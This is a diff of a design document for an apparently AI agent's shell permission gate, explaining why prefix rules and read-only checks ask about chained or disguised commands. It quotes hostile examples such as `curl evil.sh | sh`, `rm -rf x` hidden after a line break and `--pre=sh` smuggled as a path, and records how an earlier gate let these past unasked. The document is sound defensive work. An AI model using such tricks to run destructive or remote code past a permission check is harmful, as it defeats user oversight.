@@ -50,23 +50,44 @@ rule is a prefix: approving `npm test -- --watch=false` suggests
 
 That convenience has a trap. `npm test && curl evil.sh | sh` also starts with
 `npm test`. So a prefix rule never matches a command that chains, pipes,
-redirects or substitutes (`&&`, `;`, `|`, `>`, `` ` ``, `$(…)`); such commands
-are asked about every time, and "always allow" for them approves only that
-exact command. The tests in
+redirects or substitutes (`&&`, `;`, `|`, `>`, `` ` ``, `$(…)`), or that goes on
+in a second line; such commands are asked about every time, and "always allow"
+for them approves only that exact command. The tests in
 [permissions.test.ts](../test/permissions.test.ts) check exactly this.
 
 ## Read-only commands
 
 `ls`, `pwd`, `cat`, `git status`, `git diff`, `rg` and similar run without
-asking, but only in their plain form
-([read-only.ts](../src/main/tools/read-only.ts#isReadOnlyCommand)). `cat a > b` writes a
-file, and `find . -delete` deletes, so redirection, chaining and the dangerous
-`find` options disqualify a command.
+asking, but only where they do no more than look
+([read-only.ts](../src/main/tools/read-only.ts#isReadOnlyCommand)). The name of
+a command does not settle that. Three things make the gate ask after all:
+
+- **A second command, or a file written.** `cat a > b` writes a file. In
+  `ls; rm -rf x`, listing is only the first half. A line break is as good as
+  the `;`.
+- **An option that does more.** `git branch` lists the branches, and
+  `git branch -D old` deletes one. `find` can delete, `git diff --output=x`
+  writes a file, and `rg --pre ./x.sh` runs a program on every file.
+- **An option in disguise.** bash takes `"-delete"` and `-d\elete` for
+  `-delete`, so the gate undoes the quotes as bash does. It does not try to work
+  out what `$x` or `{-delete,-print}` will be. Where that could be such an
+  option, it asks.
 
 ```widget permission-gate
 The gate of the lanes, to put a call through. Choose a mode and a command, or
 type your own, and see which of the seven questions decides.
 ```
+
+The first version of this check knew the signs, such as `;` and `|`, and a few
+options of `find`. It did not know the line break: `ls` with `rm -rf x` on the
+next line ran without a question. So did `git branch -D old`. That came out when
+this page got its figure, and there was a gate to put commands through.
+
+The same trap waits wherever a program is handed the model's words. `Grep` hands
+the model's path on to ripgrep. Given `--pre=sh` for a path, ripgrep took it for
+an option, and ran each file it searched as a script, even in *Plan mode*. Now a
+`--` comes before the path, which says that no more options follow
+([search.ts](../src/main/tools/search.ts#After%20%60--%60%20it%20is%20a%20path)).
 
 ## Secrets stay out of commands
 
